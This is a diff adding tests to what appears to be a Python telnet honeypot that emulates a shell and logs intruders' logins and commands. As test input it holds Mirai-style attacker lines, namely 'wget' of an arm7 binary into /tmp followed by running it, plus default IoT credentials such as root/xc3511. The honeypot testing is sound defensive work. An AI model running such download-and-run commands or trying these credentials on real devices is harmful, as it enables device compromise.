@@ -125,3 +125,75 @@ def test_console_reads_sessions(tmp_path):
     assert rows[0]["label"] == "enable ; /bin/busybox <check> ; cd /tmp ; wget <url> ; sh x.sh" \
         or rows[0]["label"].startswith("enable ; /bin/busybox <check>")
     assert command_sequence([]) is None
+
+
+def run_shell_bytes(cfg, script):
+    """Like run_shell, with raw bytes, and each send split into the given pieces."""
+    port = free_port()
+    pipeline = Pipeline("t", 1000, [])
+    shells = Shells([port], cfg, pipeline, host="127.0.0.1")
+
+    async def main():
+        await shells.start()
+        try:
+            reader, writer = await asyncio.open_connection("127.0.0.1", port)
+            seen = b""
+            for wait_for, pieces in script:
+                while wait_for not in seen:
+                    seen += await asyncio.wait_for(reader.read(4096), 2)
+                seen = b""
+                for piece in pieces:
+                    writer.write(piece)
+                    await writer.drain()
+                    await asyncio.sleep(0.05)
+            await asyncio.sleep(0.2)
+            writer.close()
+            await asyncio.sleep(0.2)
+        finally:
+            await shells.stop()
+    asyncio.run(main())
+    return drain(pipeline)
+
+
+def test_negotiation_cut_between_reads_stays_out_of_the_user_name():
+    from flensburg.shell import split_telnet
+    assert split_telnet(b"\xff") == (b"", b"\xff")
+    assert split_telnet(b"\xff\xfe") == (b"", b"\xff\xfe")
+    assert split_telnet(b"\xff\xfe\x01root") == (b"root", b"")
+    recs = run_shell_bytes(ShellConfig(capture_credentials=True, login="listed"), [
+        (b"login: ", [b"\xff", b"\xfe\x01root\r\n"]), (b"Password: ", [b"xc3511\r\n"]),
+        (b"# ", [b"exit\r\n"]),
+    ])
+    d = recs[0]["detail"]
+    assert d["logins"] == [["root", "xc3511"]] and d["logged_in"]
+
+
+def test_and_or_and_downloads_like_a_shell():
+    s = Session(ShellConfig())
+    assert s.run_line("/bin/busybox cat /proc/self/exe || cat /proc/self/exe").count(
+        b"\x7fELF") == 1
+    out = s.run_line("cd /tmp/; wget http://198.51.100.2/arm7 -O .y 2>/dev/null && ls .y && "
+                     "echo __UP1__")
+    assert out == b".y\r\n__UP1__\r\n"
+    assert s.run_line("cat /nope && echo bad || echo good").endswith(b"good\r\n")
+    assert b"PING 1.1.1.1" in s.run_line("ping -c 1 1.1.1.1")
+    assert s.run_line("touch /tmp/.t && echo __OK__ && rm -f /tmp/.t") == b"__OK__\r\n"
+    assert "/tmp/.t" not in s.files
+
+
+def test_binary_lines_hang_up():
+    rpc = b"\x80\x00\x00(r\xfe\x1d\x13\x00\x00\x00\x00\x00\x00\x00\x02\x00\x01\x86\xa0\r\n"
+    recs = run_shell_bytes(ShellConfig(login="listed"), [
+        (b"login: ", [b"root\r\n"]), (b"Password: ", [b"xc3511\r\n"]),
+        (b"# ", [rpc * 6]),
+    ])
+    d = recs[0]["detail"]
+    assert d["ended"] == "garbage" and len(d["commands"]) < 6
+
+
+def test_binary_user_name_never_gets_in():
+    recs = run_shell_bytes(ShellConfig(login="any"), [
+        (b"login: ", [b"\x80\x00\x00(\x01\x02\r\n"]), (b"Password: ", [b"x\r\n"]),
+        (b"login: ", [b"x\r\n"]),
+    ])
+    assert recs[0]["detail"]["logged_in"] is False
